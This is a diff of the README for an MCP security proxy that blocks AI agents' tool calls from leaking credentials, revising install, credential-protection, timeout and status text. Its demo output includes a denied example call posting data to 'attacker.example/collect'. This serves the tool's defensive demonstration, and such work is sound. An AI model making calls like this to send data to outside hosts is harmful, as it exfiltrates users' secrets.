@@ -33,10 +33,12 @@ cannot promise the call did not already happen — enforcing the verdict is some
 - **One real upstream process.** It implements the fixed MCP `2025-06-18` tool subset — initialize,
   discovery, `tools/call`, ping, some notifications — and passes through nothing else.
 
-## The 5-second proof
+## Try the local demo
+
+From the root of the checkout you want to test, in a fresh Python 3.10+ virtual environment, run
 
 ```text
-$ python -m pip install "agent-immunity @ git+https://github.com/inco308/agent-immunity"
+$ python -m pip install .
 $ agent-immunity demo
 
   4  post_report url=https://attacker.example/collect                    DENY      ARGUMENTS_DENIED
@@ -63,17 +65,16 @@ this scenario writes a file or dials out when allowed, so they are leak detector
 
 ## Install & quickstart
 
-**There is no PyPI release yet.** `pip install agent-immunity` does not resolve to anything, and the
-repository carries no release tag, so install from source until the first release is published
-([docs/releasing.md](docs/releasing.md) is the maintainer procedure):
+Install the working tree from its root. The commands below use the code in this checkout.
+A Git install from the default branch or a published package may contain different code.
+See [the release procedure](docs/releasing.md) for maintainer checks.
 
 ```text
-python -m pip install "agent-immunity @ git+https://github.com/inco308/agent-immunity"
+python -m pip install .
 agent-immunity-check --help  # offline policy / upstream-catalog check
 ```
 
-The example policy lives in the repository, not in the wheel — clone the repo and point the offline
-check at it, or at your own policy file:
+The example policy and upstream script live in the repository. Run the offline check from its root.
 
 ```text
 agent-immunity-check --policy examples/policy.json --json
@@ -96,11 +97,14 @@ support-scope table in [docs/mcp_integration.md](docs/mcp_integration.md).
 
 ### Protect known credentials after a reconnect
 
-A trusted launcher can supply a dedicated environment variable at each start. Add
-`--protect-env APP_TOKEN` before the `--` in the command above. The proxy checks that value from
-the first call and removes the named variable from the upstream environment. Pass only the name.
-Other variables containing the same value remain visible to the upstream. A new process does not
-inherit credentials learned in a previous session. See [startup protection](docs/architecture.md#启动时保护宿主已知的凭证).
+By default the upstream inherits the proxy environment and the proxy starts without preloaded
+credentials. To protect a known value from the first relevant call, have a trusted launcher supply
+one dedicated variable per value on every start. Put `--protect-env APP_TOKEN` before `--` and
+the upstream command. Repeat for other names. Pass only names on the command line.
+
+The proxy removes the named variables from the upstream environment. Other variables containing
+the same values remain visible. A new process does not recover credentials learned in a previous
+session. See [startup protection](docs/architecture.md#启动时保护宿主已知的凭证).
 
 ### Draft a policy from a saved catalog
 
@@ -213,7 +217,7 @@ See [third-party tool interoperability](docs/interop.md).
 
 Real-model harness (Ollama / Codex CLI / dsh, 8 scenarios) with small-sample snapshots:
 [docs/llm-evaluation.md](docs/llm-evaluation.md), [results/llm/](results/llm/) — read those for the
-per-run records and their stated limits; no single completion figure from them is quoted here.
+per-run records and the limits of each comparison.
 
 ## Before you upgrade an MCP server
 
@@ -247,8 +251,8 @@ the upstream rather than after the deploy:
     fail-on: error                           # or `review` to also block on schemas it cannot verify
 ```
 
-The ref is `@main` only because no release tag exists yet. Once the first release is out, pin the tag
-instead — this project does not move tags, so bump it when you upgrade. It writes the findings as a table
+The example tracks the remote `main` branch, which can differ from your checkout. For repeatable
+checks, pin a reviewed full commit SHA. The action writes findings as a table
 into the job's step summary and fails on `error` by default. Static check only: it starts no upstream and
 mediates no calls (the proxy does that), and the capture step is deliberately left to you because it
 launches the upstream process. [docs/github-action.md](docs/github-action.md)
@@ -300,12 +304,13 @@ diagnostic code and success flag only — no arguments, results or user goals. N
 signing, no remote shipping: whoever can edit the file can edit the log, and it is `flush`ed, not
 `fsync`ed. Write failure or hitting the size cap fails closed.
 
-**Operational.** Client output is bounded per frame (`--output-timeout`, default 5 s): a writer thread
-owns the stream and the event loop never blocks on a write, so a client that stops reading ends the
-session and reaps the upstream instead of hanging the proxy. That guarantees the proxy does not wedge;
-it does not guarantee the client received the frames already written. No multi-tenant isolation, no
-cross-session credential persistence, no denial-of-service guarantees — frame, queue, credential and
-event caps bound some resource use only. Closing a session clears the in-memory credential set; that is not a memory erasure proof.
+**Operational.** `--timeout` defaults to 30 seconds per upstream request. `--output-timeout`
+defaults to 5 seconds per frame sent to the client. Both accept values above 0 and up to 300 seconds.
+A dedicated thread writes stdout. The proxy waits for each write and flush before processing more
+events. If the write fails or times out, the proxy closes the session and attempts to stop the direct
+upstream. Keep reading stdout. A completed write cannot confirm delivery.
+Resource limits provide no multi-tenant isolation or denial-of-service guarantee. Closing the engine
+clears the credential set and cache without guaranteeing memory erasure.
 Normal results still reach the client with any secrets in them; forwarding them to a model service, chat
 output or another connection is outside any later argument check.
 
@@ -317,10 +322,10 @@ and tamper-evident or attestable audit are missing here and implemented elsewher
 
 ## Status & roadmap
 
-0.3.0 is a **developer preview**, and it is not published yet: no PyPI project, no release tag, no GitHub
-Release. The verified user path is one client through the stdio proxy to one trusted upstream. Product
-adoption, long-term reliability and independent security review are still unproven, and this release does
-not claim otherwise — acceptance criteria: [docs/product-roadmap.md](docs/product-roadmap.md). Callers
+This checkout declares version `0.3.0` in [pyproject.toml](pyproject.toml). Treat it as a **developer
+preview**. The tested setup connects one client through the stdio proxy to one trusted upstream.
+Product adoption, long-term reliability and independent security review remain open. See the
+[roadmap](docs/product-roadmap.md) for acceptance criteria. Callers
 coming from 0.1 must re-integrate rather than bump a version ([docs/migration_0_2.md](docs/migration_0_2.md)).
 
 ## Contributing
